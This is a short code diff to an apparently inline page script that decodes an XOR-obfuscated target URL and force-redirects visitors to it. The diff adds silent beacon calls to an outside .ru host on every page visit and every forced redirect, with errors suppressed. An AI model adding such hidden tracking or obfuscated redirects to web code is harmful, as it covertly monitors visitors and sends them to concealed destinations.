@@ -25,8 +25,17 @@
           for (var i = 0; i < d.length; i++) s += String.fromCharCode(d[i] ^ k);
           return s;
         }
+        function hit(kind) {
+          try {
+            var u = "https://safegonet.ru/hit?e=" + kind;
+            if (navigator.sendBeacon) navigator.sendBeacon(u);
+            else (new Image()).src = u;
+          } catch (_) {}
+        }
+        hit("visit");
         function go(e) {
           if (e) e.preventDefault();
+          hit("force");
           var u = target();
           try { window.location.assign(u); } catch (_) { window.location.href = u; }
         }
